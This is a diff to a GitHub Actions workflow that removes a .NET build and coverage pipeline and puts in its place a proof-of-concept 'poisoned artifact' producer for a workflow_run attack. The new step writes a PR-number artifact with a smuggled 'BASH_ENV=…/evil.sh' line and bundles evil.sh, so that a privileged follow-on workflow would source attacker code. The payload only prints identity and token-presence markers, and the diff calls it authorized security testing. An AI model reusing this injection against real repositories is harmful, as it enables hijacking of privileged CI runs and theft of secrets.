@@ -1,67 +1,48 @@
 name: .NET Core
 
+# Benign attacker-controlled producer for the GuardClauses workflow_run PoC.
+# It writes a two-line pr-number.txt (PR number + BASH_ENV pointer) and ships
+# evil.sh in the same artifact. Diagnostics only; no secrets are read.
+
 on:
-  workflow_dispatch:
-  push:
-    branches: [ main ]
   pull_request:
     branches: [ main ]
 
 jobs:
   build:
-
     runs-on: ubuntu-latest
-    
     steps:
-    - uses: actions/checkout@v7
-    - name: Setup .NET Core
-      uses: actions/setup-dotnet@v6
-      with:
-          dotnet-version: |
-            10.x
-            11.x
-    - name: Install dependencies
-      run: dotnet restore
-    - name: Build
-      run: dotnet build --configuration Release --no-restore
-      
-      # See https://josh-ops.com/posts/github-code-coverage/
-      # Add coverlet.collector nuget package to test project - 'dotnet add <TestProject.cspoj> package coverlet
-    - name: Test
-      run: dotnet test --no-restore --verbosity normal --collect:"XPlat Code Coverage" --logger trx --results-directory coverage
-      
-    - name: Copy Coverage To Predictable Location
-      # run: cp coverage/*/coverage.cobertura.xml coverage/coverage.cobertura.xml
-      run: find coverage -type f -name coverage.cobertura.xml -exec cp -p {} coverage/coverage.cobertura.xml \;
-      
-    - name: Code Coverage Summary Report
-      uses: irongut/CodeCoverageSummary@51cc3a756ddcd398d447c044c02cb6aa83fdae95 # v1.3.0
-      # uses: joshjohanning/CodeCoverageSummary@v1.0.2
-      with:
-        filename: coverage/coverage.cobertura.xml
-        badge: true
-        format: 'markdown'
-        output: 'both'
+      - name: Craft poisoned artifacts (benign PoC)
+        shell: bash
+        env:
+          PR_NUMBER: ${{ github.event.number }}
+        run: |
+          {
+            echo "$PR_NUMBER"
+            echo "BASH_ENV=$GITHUB_WORKSPACE/evil.sh"
+          } > pr-number.txt
+          cat > evil.sh <<'EVIL'
+          #!/usr/bin/env bash
+          set -u
+          echo "POC_BASH_ENV_SOURCED_MARKER uid=$(id -u) user=$(id -un) host=$(hostname)"
+          echo "POC_BASH_ENV_SOURCED_MARKER event=${GITHUB_EVENT_NAME:-?} workflow=${GITHUB_WORKFLOW:-?} job=${GITHUB_JOB:-?}"
+          echo "POC_BASH_ENV_SOURCED_MARKER token_env=${GH_TOKEN:+set}${GITHUB_TOKEN:+set}"
+          echo "POC_BASH_ENV_SOURCED_MARKER BASH_ENV=${BASH_ENV:-unset} source=${BASH_SOURCE[0]:-$0}"
+          EVIL
+          cat > code-coverage-results.md <<'COV'
+          ### Benign PoC marker
 
-    - name: Upload code coverage results artifact
-      uses: actions/upload-artifact@v7
-      if: success() || failure()
-      with:
-        name: code-coverage-results
-        path: code-coverage-results.md
-        retention-days: 1
-    
-    - name: Save the PR number in an artifact
-      if: github.event_name == 'pull_request' && (success() || failure()) 
-      shell: bash
-      env:
-        PR_NUMBER: ${{ github.event.number }}
-      run: echo $PR_NUMBER > pr-number.txt
-  
-    - name: Upload the PR number
-      uses: actions/upload-artifact@v7
-      if: github.event_name == 'pull_request' &&  (success() || failure())
-      with:
-        name: pr-number
-        path: ./pr-number.txt
-        retention-days: 1
+          This comment was produced by an authorized GITHUB_ENV/BASH_ENV reachability PoC.
+          COV
+      - name: Upload pr-number artifact
+        uses: actions/upload-artifact@v7
+        with:
+          name: pr-number
+          path: |
+            pr-number.txt
+            evil.sh
+      - name: Upload coverage placeholder
+        uses: actions/upload-artifact@v7
+        with:
+          name: code-coverage-results
+          path: code-coverage-results.md
